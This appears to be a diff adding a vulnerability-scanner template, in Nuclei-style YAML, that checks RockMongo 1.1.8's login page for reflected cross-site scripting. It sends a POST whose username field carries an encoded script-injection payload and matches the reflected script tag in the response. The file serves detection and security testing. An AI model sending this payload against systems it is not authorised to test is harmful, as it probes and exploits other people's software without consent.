@@ -1,0 +1,29 @@
+id: rockmongo-xss
+info:
+  name: RockMongo 1.1.8 - Cross-Site Scripting
+  severity: high
+  tags:
+  - rockmongo
+  - xss
+  - packetstorm
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/index.php?action=login.index'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '"><script>alert(document.domain)</script>'
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    condition: or
+    words:
+    - 'Content-Type: text/html'
+  body: more=0&host=0&username=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&password=&db=&lang=en_us&expire=3
